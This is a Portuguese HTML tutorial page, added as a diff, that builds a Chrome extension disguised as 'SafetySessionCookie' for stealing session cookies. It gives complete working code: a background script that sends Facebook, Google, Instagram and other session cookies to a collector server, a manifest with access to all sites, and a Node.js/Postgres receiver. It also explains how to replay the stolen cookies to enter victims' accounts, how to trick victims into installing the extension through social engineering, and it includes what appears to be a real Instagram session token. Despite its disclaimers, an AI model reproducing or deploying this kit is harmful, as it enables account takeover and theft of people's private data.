@@ -1,0 +1,511 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Criação de Extensão Maliciosa para Captura de Cookies de Sessão (Estudo)</title>
+    <link rel="stylesheet" href="../../componentes/estilo-global.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+</head>
+<body>
+ <header class="header-container">
+    <img src="../../images/Portal.jpg" class="logo">
+    <h1>Extensão Maliciosa Captura de Cookies de Sessão</h1>
+    
+     <nav>
+        <a href="../../index.html">Início</a> 
+        <a href="comandos.html">Comandos</a> 
+        <a href="scripts.html">Scripts</a> 
+    </nav>
+</header>
+
+  <div class="container">
+
+   <section class="introdução">
+      <p>Extensões maliciosas são programas aparentemente inofensivos adicionados ao navegador que, na realidade, realizam atividades sem o conhecimento do usuário, como capturar cookies de sessão, monitorar atividades de navegação ou roubar credenciais. São um dos métodos mais utilizados por atacantes para comprometer contas e coletar informações sensíveis, pois muitas vezes passam despercebidas pelas vítimas, que acreditam estar instalando algo útil ou seguro em seus navegadores.</p>
+   </section>
+
+   <section class="banco-dados">
+    <h2>🔹 Banco de Dados (NeonDB)</h2>
+    <p>
+        Utilizamos o <strong>NeonDB</strong>, um banco de dados PostgreSQL na nuvem, para armazenar os cookies de sessão capturados pela extensão.
+        Ele permite visualizar e analisar os dados de forma organizada, garantindo fácil gerenciamento durante os estudos sobre extensões maliciosas.
+        A tabela abaixo é criada no NeonDB para armazenar cada cookie capturado juntamente com o domínio, nome do cookie, valor e a data/hora de captura em <code>America/Sao_Paulo</code>:
+    </p>
+    <pre>
+CREATE TABLE IF NOT EXISTS cookies_sessao (
+    id SERIAL PRIMARY KEY,
+    dominio TEXT,
+    cookie_name TEXT,
+    cookie_value TEXT,
+    capturado_em TIMESTAMP DEFAULT (NOW() AT TIME ZONE 'America/Sao_Paulo')
+);
+    </pre>
+    <p>
+        Após criada, a tabela é automaticamente preenchida pelos dados enviados pela extensão via servidor Node.js, permitindo acompanhar os testes de captura em tempo real.
+    </p>
+</section>
+
+   <section class="estrutura">
+    <h2>🔹 Estrutura do Projeto</h2>
+    <p>
+        Para organizar este estudo de forma limpa, foi criado o diretório <code>cookies_neon</code>, que armazena todo o projeto de captura de cookies de sessão:
+    </p>
+   
+    <div style="text-align: center;">
+    <img 
+        src="images/estrutura.png" 
+        alt="estrutura" 
+        width="350" 
+        height="250" 
+        style="
+            border: 3px solid #ccc; 
+            border-radius: 10px; 
+            margin: 15px auto; 
+            display: block;
+        ">
+    </div>
+    
+    <p>Exemplo de Diretório utilizado, você pode usar outro diretório do seu gosto::</p>
+      <pre>~/Ferramentas/Cookies/cookies_neon/safetycookie_node</pre>
+
+    <ul>
+        <li>
+            <code>cookies_neon/</code>: pasta principal contendo os arquivos relacionados à extensão:
+            <ul>
+                <li><code>background.js</code>: script que monitora e envia cookies de sessão.</li>
+                <li><code>icon.png</code>: ícone da extensão exibido no navegador.</li>
+                <li><code>manifest.json</code>: arquivo de configuração da extensão.</li>
+            </ul>
+        </li>
+
+        <p>Para rodar o servidor Node.js, é necessário instalar as dependências:</p>
+        <pre>npm install express pg cors dotenv moment-timezone</pre>
+        <p> Este comando cria os arquivos <code>package.json</code> , <code>package-lock.json</code> , e a pasta <code>node_modules</code> dentro do diretório safetycookie_node</p>
+        <p>Esses pacotes são responsáveis por gerenciar o servidor, conexões com o NeonDB, controle de CORS, variáveis de ambiente e ajuste do horário para São Paulo.</p>
+
+        <li>
+            <code>safetycookie_node/</code>: subdiretório dentro de <code>cookies_neon</code>, onde fica o servidor Node.js responsável por receber e armazenar os cookies no banco de dados NeonDB:
+            <ul>
+                <li><code>index.js</code>: script principal do servidor Node.js.</li>
+                <li><code>node_modules/</code>: dependências necessárias do Node.js.</li>
+                <li><code>package.json</code> e <code>package-lock.json</code>: arquivos de controle das dependências e configurações do projeto Node.</li>
+                <li><code>.env</code>: arquivo que armazena de forma segura a URL de conexão com o NeonDB.</li>
+            </ul>
+        </li>
+    </ul>
+    <p>
+        Essa estrutura permite separar de forma clara o que faz parte da extensão e o que faz parte do servidor, facilitando o entendimento, a manutenção e o estudo organizado do projeto.
+    </p>
+</section>
+
+<section class="ativar-servidor">
+    <h2>🔹 Como Ativar o Servidor Node.js</h2>
+    <p>
+        Para iniciar o servidor responsável por receber os cookies capturados pela extensão e armazená-los no NeonDB,
+        utilize o comando abaixo dentro do diretório <code>safetycookie_node</code>:
+    </p>
+    <pre>cd ~/Ferramentas/Cookies/cookies_neon/safetycookie_node</pre>
+    <p>Em seguida, execute:</p>
+    <pre>npx nodemon index.js</pre>
+    <p>
+        O <code>nodemon</code> manterá o servidor rodando em <strong>localhost</strong> na porta <strong>3000</strong>,
+        reiniciando automaticamente a cada alteração no arquivo <code>index.js</code>, facilitando os testes e ajustes durante o desenvolvimento.
+    </p>
+    <p>
+        Se preferir rodar de forma simples sem reinicialização automática, utilize:
+    </p>
+    <pre>node index.js</pre>
+    <p>
+        Com o servidor ativo, a extensão poderá enviar os cookies capturados automaticamente para o banco de dados NeonDB, onde ficarão salvos com data e hora de captura.
+    </p>
+</section>
+
+  <section class="instalacao-extensao">
+    <h2>🔹 Como Instalar a Extensão no Navegador</h2>
+    <p>
+        Para que a extensão funcione corretamente e capture os cookies de sessão em seu laboratório, siga os passos abaixo:
+    </p>
+    <ol>
+        <li>
+            Acesse <code>chrome://extensions</code> no navegador Google Chrome ou Chromium.
+        </li>
+
+         <div style="text-align: center;">
+         <img
+             src="images/extensao.png"
+             alt="extensao"
+             width="800"
+             height="150"
+             style="
+                 border: 3px solid #ccc;
+                 border-radius: 10px;
+                 margin: 15px auto;
+                 display: block;
+         ">
+         </div>
+
+        <li>
+            Ative o modo <strong>Modo do desenvolvedor</strong> no canto superior direito da tela de extensões.
+        </li>
+ 
+         <div style="text-align: center;">
+         <img
+             src="images/desenvolvedor.png"
+             alt="desenvolvedor"
+             width="800"
+             height="150"
+             style="
+                 border: 3px solid #ccc;
+                 border-radius: 10px;
+                 margin: 15px auto;
+                 display: block;
+         ">
+         </div>
+
+        <li>
+            Clique em <strong>Carregar sem compactação</strong>.
+        </li>
+        <li>
+            Selecione a pasta onde estão os arquivos da extensão:
+            <ul>
+                <li><code>manifest.json</code></li>
+                <li><code>background.js</code></li>
+                <li><code>icon.png</code> (ou os ícones que configurou)</li>
+            </ul>
+        </li>
+        <li>
+            Verifique se a extensão aparece listada e está ativada.
+        </li>
+        <li>
+            Abra uma nova aba e navegue normalmente. A extensão começará a capturar cookies de sessão automaticamente e enviá-los para o servidor configurado.
+        </li>
+    </ol>
+    <p>
+        Se desejar desativar ou remover a extensão, basta acessar <code>chrome://extensions</code> novamente e desativar ou clicar em <strong>Remover</strong>.
+    </p>
+</section>
+
+  <section class="captura-cookies">
+    <h2>🔹 Capturando os Cookies de Sessão</h2>
+    <p>
+        Antes de utilizar os cookies para login em outro navegador, você precisa capturar os cookies de sessão utilizando a extensão. 
+        Para isso:
+    </p>
+    <ul>
+        <li>Acesse a <strong>conta alvo no Facebook</strong> ou outra plataforma no navegador onde a extensão está instalada.</li>
+        <li>Realize o login normalmente com usuário e senha, ou aguarde o usuário alvo realizar o login.</li>
+        <li>Com a extensão ativa, os <strong>cookies de sessão (c_user e xs no caso do Facebook)</strong> serão capturados automaticamente.</li>
+        <li>Você poderá visualizar os cookies capturados diretamente no seu <strong>NeonDB</strong> ou utilizando o endpoint <code>/cookies</code> do servidor Node.js.</li>
+        <li>Esses cookies são essenciais para realizar o login em outro navegador sem precisar das credenciais originais.</li>
+    </ul>
+</section>
+
+  <section class="injetar-cookies">
+    <h2>🔹 Login sem senha usando cookies de sessão</h2>
+    <p>Após capturar os cookies de sessão com a extensão, é possível realizar login em outra máquina ou navegador sem precisar da senha da vítima, apenas injetando os cookies capturados no navegador de destino.</p>
+
+    <h3>Como fazer:</h3>
+    <ol>
+        <li>Abra o navegador onde deseja acessar a conta da vítima.</li>
+        <li>Acesse o site correspondente (por exemplo, <code>facebook.com</code>).</li>
+        <li>Abra o <strong>Console do DevTools</strong> (<kbd>Ctrl</kbd> + <kbd>Shift</kbd> + <kbd>I</kbd> ou F12) e selecione a aba <strong>Console</strong>.</li>
+        <li>Copie e cole os cookies capturados no console do navegador, um por linha, no seguinte formato:
+        <pre><code>document.cookie = "c_user=SEU_ID_DE_USUARIO; domain=.facebook.com; path=/";
+document.cookie = "xs=SEU_TOKEN_DE_SESSAO; domain=.facebook.com; path=/";</code></pre>
+    Substitua <code>SEU_ID_DE_USUARIO</code> e <code>SEU_TOKEN_DE_SESSAO</code> pelos valores capturados.
+    Depois pressione <strong>Enter</strong> e atualize a página: o login será realizado sem precisar de senha.
+        </li>
+
+        <li>Após colar todos os cookies necessários, pressione <kbd>Enter</kbd> para executar.</li>
+        <li>Atualize a página (F5) e você estará logado na conta da vítima sem precisar da senha.</li>
+    </ol>
+
+    <h3>Imagens demonstrativas:</h3>
+    <p>Você pode adicionar aqui imagens mostrando o passo a passo visual para facilitar o entendimento do processo.</p>
+
+    <div class="alert">
+        ⚠ <strong>Aviso:</strong> Este método é utilizado para fins educacionais e demonstração de conscientização em cibersegurança, mostrando o quão grave é o roubo de cookies de sessão. O uso indevido desta técnica é crime.
+    </div>
+</section>
+
+  <section class=resumo">  
+    <p>Esta seção resume de forma clara e rápida os pontos essenciais do projeto, incluindo a criação e uso do arquivo <code>.env</code>, o funcionamento do servidor Node.js, a estrutura e operação da extensão no Chrome, além dos testes práticos realizados para comprovar a captura de cookies de sessão no NeonDB de forma organizada e funcional.</p>
+
+    <h2>🔹 Variável <code>.env</code></h2>
+    <p>Arquivo <code>.env</code> criado para segurança e praticidade:</p>
+    <pre>NEONDB_URL="postgresql://usuario:senha@ep-servidor.neon.tech/neondb?sslmode=require"</pre>
+
+    <h2>🔹 Servidor Node.js</h2>
+    <ul>
+        <li>Recebe cookies via POST e armazena no NeonDB.</li>
+        <li>Endpoint <code>/cookies</code> para listar últimos registros.</li>
+        <li>Hora configurada em <strong>America/Sao_Paulo</strong>.</li>
+    </ul>
+
+    <h2>🔹 Extensão do Chrome</h2>
+    <ul>
+        <li><code>manifest.json</code> configurado com permissões adequadas.</li>
+        <li><code>background.js</code> monitora alterações em cookies de sessão e envia ao servidor.</li>
+        <li>Ícone profissional adicionado.</li>
+        <li>Instalação manual via <code>chrome://extensions</code>.</li>
+    </ul>
+
+    <h2>🔹 Testes Práticos</h2>
+    <div class="check">
+        ✅ Cookies de Facebook, Instagram, Google, YouTube, Twitter, LinkedIn, TikTok, Mercado Livre, Shopee, Deepseek testados manualmente.<br>
+        ✅ Confirmação de capturas no NeonDB com horário correto.<br>
+        ✅ Extensão funcional e operando silenciosamente.
+    </div>
+  </section>
+
+  <section class="scripts-injecao">
+    <h2>🔹 Scripts de Injeção de Cookies por Plataforma</h2>
+    <p>
+        Utilize os scripts abaixo em <strong>outro navegador ou máquina de teste</strong> para realizar login sem as credenciais,
+        apenas colando no console do navegador. <br>
+        <strong>Use apenas em ambientes de laboratório.</strong>
+    </p>
+
+    <h3>2️⃣ Instagram</h3>
+    <pre><code>document.cookie = "sessionid=52701284419:N5yykj5k0r7enV:7:AYdN3Px63CcQzgSfefsebDwNSEBnOYgFZihhoK0JFg; domain=.instagram.com; path=/";;
+document.cookie = "ds_user_id=52701284419; domain=.instagram.com; path=/";</code></pre>
+
+    <h3>3️⃣ Google</h3>
+    <pre><code>document.cookie = "SID=abc123sidtest; domain=.google.com; path=/";
+document.cookie = "HSID=xyz456hsidtest; domain=.google.com; path=/";
+document.cookie = "SSID=lmn789ssidtest; domain=.google.com; path=/";</code></pre>
+
+    <h3>4️⃣ YouTube</h3>
+    <pre><code>document.cookie = "SID=abc123sidtestyt; domain=.youtube.com; path=/";
+document.cookie = "HSID=xyz456hsidtestyt; domain=.youtube.com; path=/";
+document.cookie = "SSID=lmn789ssidtestyt; domain=.youtube.com; path=/";</code></pre>
+
+    <h3>5️⃣ Twitter</h3>
+    <pre><code>document.cookie = "auth_token=authTokenTwitterTest; domain=.twitter.com; path=/";
+document.cookie = "ct0=ct0TwitterTest; domain=.twitter.com; path=/";</code></pre>
+
+    <h3>6️⃣ LinkedIn</h3>
+    <pre><code>document.cookie = "li_at=liAtLinkedInTest; domain=.linkedin.com; path=/";</code></pre>
+
+    <h3>7️⃣ TikTok</h3>
+    <pre><code>document.cookie = "sid_tt=sidTikTokTest; domain=.tiktok.com; path=/";</code></pre>
+
+    <h3>8️⃣ Mercado Livre</h3>
+    <pre><code>document.cookie = "cookieId=cookieIdMLTest; domain=.mercadolivre.com.br; path=/";
+document.cookie = "userId=userIdMLTest; domain=.mercadolivre.com.br; path=/";</code></pre>
+
+    <h3>9️⃣ Shopee</h3>
+    <pre><code>document.cookie = "SPC_EC=spcEcShopeeTest; domain=.shopee.com.br; path=/";</code></pre>
+
+    <h3>🔟 Deepseek</h3>
+    <pre><code>document.cookie = "intercom-session-guh50jw4=intercomDeepseekTest; domain=.deepseek.com; path=/";</code></pre>
+</section>
+
+  <section class="consideracoes-finais">
+    <h2>🔹 Sobre a Extensão e Riscos de Publicação</h2>
+    <p>
+        Esta extensão não foi publicada na <strong>Chrome Web Store</strong> porque extensões com funcionalidades de coleta de cookies de sessão são bloqueadas pelo Google por violarem políticas de privacidade e segurança do usuário. Extensões desse tipo, se forem detectadas, são removidas automaticamente da loja ou impedidas de serem instaladas pelos sistemas de proteção do navegador.
+    </p>
+
+    <h2>🔹 Como Extensões Maliciosas São Instaladas em Vítimas</h2>
+    <p>
+        No mundo real, cibercriminosos utilizam técnicas de <strong>engenharia social</strong> para fazer vítimas instalarem manualmente extensões maliciosas:
+    </p>
+    <ul>
+        <li>
+            Envio da extensão em um arquivo <code>.zip</code> via WhatsApp, Telegram ou e-mail, usando pretextos como “veja este recurso para seu navegador” ou “atualização do Chrome”.
+        </li>
+        <li>
+            Se tiverem acesso físico ao dispositivo, podem transferir os arquivos diretamente e instalar manualmente via <code>chrome://extensions</code> com o modo de desenvolvedor.
+        </li>
+        <li>
+            Utilização de sites falsos que simulam pop-ups de atualização do navegador, induzindo o usuário a baixar e instalar a extensão acreditando ser legítima.
+        </li>
+    </ul>
+
+    <h2>🔹 Funcionamento no Dispositivo da Vítima</h2>
+    <p>
+        Após a instalação, a extensão passa a coletar cookies de sessão e enviá-los para o servidor Node.js configurado pelo atacante, que deve estar ativo para receber os dados.
+    </p>
+
+    <h2>🔹 Aviso de Responsabilidade</h2>
+    <p>
+        Este material é apenas para fins educacionais e de conscientização. Nunca utilize extensões ou ferramentas de coleta de dados em dispositivos de terceiros sem autorização explícita. O uso sem consentimento é crime e viola leis de privacidade. Se desejar realizar testes, utilize <strong>apenas em ambientes de laboratório controlados</strong> ou com o consentimento explícito dos envolvidos.
+    </p>
+</section>
+
+    <h2>🔹 Reflexão</h2>
+    <ul>
+        <li>Como extensões maliciosas podem operar.</li>
+        <li>Como dados podem ser coletados sem o usuário perceber.</li>
+        <li>Como conscientizar usuários leigos sobre riscos reais.</li>
+    </ul>
+
+    <h2>🔹 Visualizar os Códigos</h2>
+    <p>
+        Para entender cada etapa com comentários simples:
+        <button onclick="abrirModal()">Clique aqui para abrir os códigos</button>
+    </p>
+
+    <!-- Modal -->
+    <div id="modal">
+        <div id="modal-content">
+            <button id="fechar-btn" onclick="fecharModal()">Fechar</button>
+
+            <h3>📄 Código: <code>background.js</code></h3>
+            <pre id="backgroundCode">// 🚩 Lista de cookies de sessão relevantes que a extensão irá monitorar
+const sessionCookieNames = {
+    "facebook.com": ["c_user", "xs"],              // Facebook: ID e token de sessão
+    "instagram.com": ["csrftoken", "ds_user_id"],  // Instagram: CSRF token e ID de usuário
+    "google.com": ["SID", "HSID", "SSID"],         // Google: cookies de sessão
+    "youtube.com": ["SID", "HSID", "SSID"],        // YouTube: mesmos cookies do Google
+    "twitter.com": ["auth_token", "ct0"],          // Twitter: tokens de sessão
+    "linkedin.com": ["li_at"],                     // LinkedIn: token de sessão
+    "tiktok.com": ["sid_tt"],                      // TikTok: ID de sessão
+    "mercadolivre.com.br": ["cookieId", "userId"], // Mercado Livre: cookie e ID de usuário
+    "shopee.com.br": ["SPC_EC"],                   // Shopee: cookie de sessão
+    "deepseek.com": ["intercom-session-guh50jw4"]  // Deepseek: session ID
+};
+
+// 🚩 Adiciona um ouvinte que será chamado toda vez que um cookie for alterado
+chrome.cookies.onChanged.addListener(function(changeInfo) {
+    if (!changeInfo.cookie || !changeInfo.cookie.domain || !changeInfo.cookie.name) {
+        return; // se faltar informação, ignora
+    }
+
+    // Remove ponto inicial do domínio (ex: ".facebook.com" -> "facebook.com")
+    const domain = changeInfo.cookie.domain.replace(/^\./, "");
+    const cookieName = changeInfo.cookie.name;   // nome do cookie
+    const cookieValue = changeInfo.cookie.value; // valor do cookie
+
+    // Verifica se é um cookie que queremos monitorar
+    if (sessionCookieNames[domain] && sessionCookieNames[domain].includes(cookieName)) {
+        // Monta objeto de dados
+        const data = {};
+        data[domain] = {};
+        data[domain][cookieName] = cookieValue;
+
+        // Envia via POST para o servidor Node.js que está escutando na porta 3000
+        fetch("http://192.168.1.2:3000", { // ajuste o IP/porta conforme seu servidor
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(data)
+        })
+        .then(() => console.log(`✅ Cookie ${cookieName} de ${domain} enviado ao servidor.`))
+        .catch(err => console.error("❌ Erro ao enviar cookie:", err));
+    }
+});
+</pre>
+            
+            <h3>📄 Código: <code>manifest.json</code></h3>
+            <pre id="manifestCode">
+{
+  "manifest_version": 3,  // ✅ Define que o manifest é versão 3 (exigido pelo Chrome)
+
+  "name": "SafetySessionCookie",  // ✅ Nome da extensão exibido no Chrome
+
+  "version": "1.0",  // ✅ Versão da extensão para controle de updates
+
+  "description": "Protege seus cookies de sessão contra roubos",  // ✅ Descrição curta que aparece na loja ou nas configurações
+
+  "icons": {     // ✅ Ícones em 16, 32, 48 e 128px para mostrar em diferentes locais no Chrome
+    "16": "icon.png",
+    "32": "icon.png",
+    "48": "icon.png",
+    "128": "icon.png"
+  }, 
+
+    "permissions": [  // ✅ Permissões que a extensão precisa:
+      "cookies",  // - cookies: ler cookies do navegador
+      "tabs",  // - tabs: acessar informações das abas
+      "storage"  // - storage: salvar dados localmente
+  ], 
+
+    "host_permissions": [   // ✅ Permissão para atuar em todos os sites
+      "<all_urls>"
+  ], 
+  
+    "background": {     // ✅ Define o background.js como service worker que roda em segundo plano
+      "service_worker": "background.js"
+  }, 
+  
+  "action": {    // ✅ Configura o botão da extensão:
+    "default_title": "SafetyCookie",  // - Título exibido ao passar o mouse
+    "default_icon": "icon.png"  // - Ícone exibido na barra do Chrome
+  } 
+}
+</pre>
+
+            <h3>📄 Código: <code>index.js</code></h3>
+            <pre id="indexCode">import express from "express"; // ✅ Importa o Express para criar o servidor HTTP
+import pkg from "pg";          // ✅ Importa o pacote pg (PostgreSQL)
+import cors from "cors";       // ✅ Importa o CORS para permitir requisições de outros domínios
+import dotenv from "dotenv";   // ✅ Importa dotenv para carregar variáveis do .env
+import moment from "moment-timezone"; // ✅ Importa moment-timezone para pegar hora de São Paulo
+
+dotenv.config(); // ✅ Carrega variáveis do arquivo .env
+
+const { Pool } = pkg;   // ✅ Extrai Pool do pacote pg para gerenciar conexões com o NeonDB
+const app = express();  // ✅ Inicializa o servidor Express
+app.use(cors());        // ✅ Habilita CORS para receber requisições de outros domínios
+app.use(express.json()); // ✅ Permite que o servidor receba dados em JSON
+
+const pool = new Pool({
+    connectionString: process.env.NEONDB_URL // ✅ Usa a URL do banco que está no .env
+});
+
+pool.connect() // ✅ Tenta conectar ao NeonDB
+    .then(() => console.log("✅ Conectado ao NeonDB")) // ✅ Log de sucesso
+    .catch(err => console.error("❌ Erro ao conectar ao NeonDB:", err)); // ✅ Log de erro
+
+// ✅ Endpoint POST para receber e armazenar cookies
+app.post("/", async (req, res) => {
+    try {
+        const cookies = req.body; // ✅ Recebe cookies em JSON
+        for (const domain in cookies) { // ✅ Percorre cada domínio recebido
+            const domainCookies = cookies[domain]; // ✅ Pega os cookies do domínio
+            for (const name in domainCookies) {    // ✅ Percorre cada cookie
+                const value = domainCookies[name]; // ✅ Valor do cookie
+
+                // ✅ Pega o horário atual de São Paulo formatado
+                const dataHoraSP = moment().tz("America/Sao_Paulo").format();
+
+                // ✅ Insere no banco: dominio, nome do cookie, valor e data/hora
+                await pool.query(
+                    "INSERT INTO cookies_sessao (dominio, cookie_name, cookie_value, capturado_em) VALUES ($1, $2, $3, $4)",
+                    [domain, name, value, dataHoraSP]
+                );
+            }
+        }
+        res.send("✅ Cookies salvos no NeonDB."); // ✅ Retorna mensagem de sucesso
+    } catch (error) {
+        console.error("❌ Erro ao salvar cookies:", error); // ✅ Log de erro
+        res.status(500).send("❌ Erro ao salvar cookies no NeonDB."); // ✅ Retorno de erro
+    }
+});
+
+// ✅ Endpoint GET para listar últimos 50 cookies salvos para consulta manual
+app.get("/cookies", async (req, res) => {
+    try {
+        const result = await pool.query(
+            "SELECT dominio, cookie_name, cookie_value, capturado_em FROM cookies_sessao ORDER BY id DESC LIMIT 50"
+        );
+        res.json(result.rows); // ✅ Retorna os registros em JSON
+    } catch (error) {
+        console.error("❌ Erro ao recuperar cookies:", error); // ✅ Log de erro
+        res.status(500).send("❌ Erro ao recuperar cookies do NeonDB."); // ✅ Retorno de erro
+    }
+});
+
+// ✅ Inicia o servidor na porta 3000
+app.listen(3000, () => {
+    console.log("🚀 Servidor rodando na porta 3000");
+});
+</pre>
+        </div>
+    </div>
+  </div>
+    <script src="script.js"></script>
+</body>
+</html>
